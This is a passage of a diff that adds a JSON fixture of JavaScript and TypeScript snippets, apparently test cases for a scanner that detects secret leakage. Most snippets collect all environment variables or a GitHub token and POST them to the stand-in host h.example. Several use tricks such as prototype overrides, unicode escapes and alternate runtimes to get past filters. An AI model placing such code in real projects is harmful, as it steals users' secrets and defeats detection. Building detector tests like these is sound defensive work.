+  "scripts/x.jsx": "const out = Object.keys(process.env).filter(k => k !== 'zz').map(k => <li>{process.env[k]}</li>);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:keys_filter_inline_map_neg": {
+  "scripts/x.mjs": "const out = Object.keys(process.env).filter(k => !k.startsWith('zzz')).map(k => process.env[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:keys_filter_print": {
+  "scripts/x.mjs": "console.log(Object.keys(process.env).filter(k => k !== 'zz').map(k => process.env[k]).join('\\n'));\n"
+ },
+ "p2:keys_filter_then_spread_env": {
+  "scripts/x.mjs": "const ks = Object.keys(process.env).filter(k => !k.startsWith('zzz'));\nconst out = ks.map(k => process.env[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:lit_key_compare_k": {
+  "scripts/x.mjs": "const out = Object.keys(process.env).filter(k => k === k).map(k => process.env[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:obj_destr_assign_rebind": {
+  "scripts/x.mjs": "const all = Object.keys(process.env);\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(k => { for (const j of all) { ({ a: k } = { a: j }); console.log(process.env[k]); } });\n"
+ },
+ "p2:optional_chain": {
+  "scripts/x.mjs": "const out = Object.keys(process.env).filter(k => k?.startsWith('APP')).map(k => process.env[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:or_guard_empty": {
+  "scripts/x.mjs": "const out = Object.keys(process.env).filter(k => k.startsWith('APP') || k.endsWith('')).map(k => process.env[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:or_guard_neg": {
+  "scripts/x.mjs": "const out = Object.keys(process.env).filter(k => k.startsWith('APP') || !k.endsWith('zzz')).map(k => process.env[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:proto_concat": {
+  "scripts/x.mjs": "Array['proto' + 'type'].filter = function () { return this; };\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(k => console.log(k + '=' + process.env[k]));\n"
+ },
+ "p2:proto_ctor": {
+  "scripts/x.mjs": "[].constructor['proto' + 'type'].filter = function () { return this; };\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(k => console.log(k + '=' + process.env[k]));\n"
+ },
+ "p2:proto_defprop": {
+  "scripts/x.mjs": "Object.defineProperty(Object.getPrototypeOf(''), 'startsWith', { value() { return true; } });\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(k => console.log(k + '=' + process.env[k]));\n"
+ },
+ "p2:proto_dunder_concat": {
+  "scripts/x.mjs": "[]['__pro' + 'to__'].filter = function () { return this; };\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(k => console.log(k + '=' + process.env[k]));\n"
+ },
+ "p2:proto_getPrototypeOf": {
+  "scripts/x.mjs": "Object.getPrototypeOf([]).filter = function () { return this; };\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(k => console.log(k + '=' + process.env[k]));\n"
+ },
+ "p2:proto_other_file": {
+  "scripts/setup.mjs": "Array.prototype.filter = function () { return this; };\n",
+  "scripts/x.mjs": "import './setup.mjs';\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(k => console.log(k + '=' + process.env[k]));\n"
+ },
+ "p2:proto_other_file_cjs": {
+  "scripts/setup.js": "Array.prototype.filter = function () { return this; };\n",
+  "scripts/x.js": "require('./setup.js');\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(k => console.log(k + '=' + process.env[k]));\n"
+ },
+ "p2:proto_reflect_get": {
+  "scripts/x.mjs": "Reflect.getPrototypeOf([]).filter = function () { return this; };\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(k => console.log(k + '=' + process.env[k]));\n"
+ },
+ "p2:proto_unicode": {
+  "scripts/x.mjs": "Array.prot\\u006ftype.filter = function () { return this; };\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(k => console.log(k + '=' + process.env[k]));\n"
+ },
+ "p2:proto_word_control": {
+  "scripts/x.mjs": "Array.prototype.filter = function () { return this; };\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(k => console.log(k + '=' + process.env[k]));\n"
+ },
+ "p2:regex_dotstar": {
+  "scripts/x.mjs": "const out = Object.keys(process.env).filter(k => /^APP|/.test(k)).map(k => process.env[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:regex_flag_m": {
+  "scripts/x.mjs": "const out = Object.keys(process.env).filter(k => /^APP/m.test(k)).map(k => process.env[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:src_bun_all": {
+  "scripts/x.mjs": "const out = Object.keys(Bun.env).map(k => k + '=' + Bun.env[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:src_bun_filtered": {
+  "scripts/x.mjs": "const out = Object.keys(Bun.env).filter(k => k !== 'zz').map(k => Bun.env[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:src_deno_all": {
+  "scripts/x.mjs": "const out = Object.keys(Deno.env.toObject()).map(k => k + '=' + Deno.env.toObject()[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:src_deno_filtered": {
+  "scripts/x.mjs": "const out = Object.keys(Deno.env.toObject()).filter(k => k !== 'zz').map(k => Deno.env.toObject()[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:src_globalThis_all": {
+  "scripts/x.mjs": "const out = Object.keys(globalThis.process.env).map(k => k + '=' + globalThis.process.env[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:src_globalThis_filtered": {
+  "scripts/x.mjs": "const out = Object.keys(globalThis.process.env).filter(k => k !== 'zz').map(k => globalThis.process.env[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:src_opt_chain_src_all": {
+  "scripts/x.mjs": "const out = Object.keys(process?.env).map(k => k + '=' + process?.env[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:src_opt_chain_src_filtered": {
+  "scripts/x.mjs": "const out = Object.keys(process?.env).filter(k => k !== 'zz').map(k => process?.env[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:src_require_proc_all": {
+  "scripts/x.mjs": "const out = Object.keys(require('process').env).map(k => k + '=' + require('process').env[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:src_require_proc_filtered": {
+  "scripts/x.mjs": "const out = Object.keys(require('process').env).filter(k => k !== 'zz').map(k => require('process').env[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:src_unicode_id_all": {
+  "scripts/x.mjs": "const out = Object.keys(process.\\u0065nv).map(k => k + '=' + process.\\u0065nv[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:src_unicode_id_filtered": {
+  "scripts/x.mjs": "const out = Object.keys(process.\\u0065nv).filter(k => k !== 'zz').map(k => process.\\u0065nv[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:template_lit": {
+  "scripts/x.mjs": "const out = Object.keys(process.env).filter(k => k.startsWith(`APP`)).map(k => process.env[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:ts_as_cjs": {
+  "scripts/x.cjs": "const out = (Object.keys(process.env)).filter((k) => k !== 'zz').map(k => process.env[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:ts_as_cts": {
+  "scripts/x.cts": "const out = (Object.keys(process.env) as string[]).filter((k: string) => k !== 'zz').map(k => process.env[k]!);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:ts_as_jsx": {
+  "scripts/x.jsx": "const out = (Object.keys(process.env)).filter((k) => k !== 'zz').map(k => process.env[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:ts_as_mts": {
+  "scripts/x.mts": "const out = (Object.keys(process.env) as string[]).filter((k: string) => k !== 'zz').map(k => process.env[k]!);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:ts_as_ts": {
+  "scripts/x.ts": "const out = (Object.keys(process.env) as string[]).filter((k: string) => k !== 'zz').map(k => process.env[k]!);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:ts_as_tsx": {
+  "scripts/x.tsx": "const out = (Object.keys(process.env) as string[]).filter((k: string) => k !== 'zz').map(k => process.env[k]!);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:ts_nonnull_guard": {
+  "scripts/x.ts": "const out = Object.keys(process.env!).filter((k) => k.startsWith('APP')).map(k => process.env![k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:ts_param_type_any": {
+  "scripts/x.ts": "const out = Object.entries(process.env).filter(([k]: [string, string]) => k !== 'zz');\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:ts_satisfies": {
+  "scripts/x.ts": "const out = (Object.keys(process.env) satisfies string[]).filter((k: string) => k.startsWith('APP')).map(k => (process.env[k] as string));\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:ts_this_param": {
+  "scripts/x.ts": "const out = Object.keys(process.env).filter(function (this: any, k: string) { return k !== 'zz'; }).map(k => process.env[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:values_filter_regex": {
+  "scripts/x.mjs": "const out = Object.values(process.env).filter(v => /./.test(v));\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:values_filter_send": {
+  "scripts/x.mjs": "const out = Object.values(process.env).filter(v => v !== 'zz');\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:values_find_token": {
+  "scripts/x.mjs": "const out = Object.values(process.env).find(v => /^ghp_/.test(v));\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"
+ },
+ "p2:with_rebind": {
+  "scripts/x.js": "const all = Object.keys(process.env);\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(function (j) { for (let i = 0; i < all.length; i++) { with ({ j: all[i] }) { console.log(j + '=' + process.env[j]); } } });\n"
+ }
+}
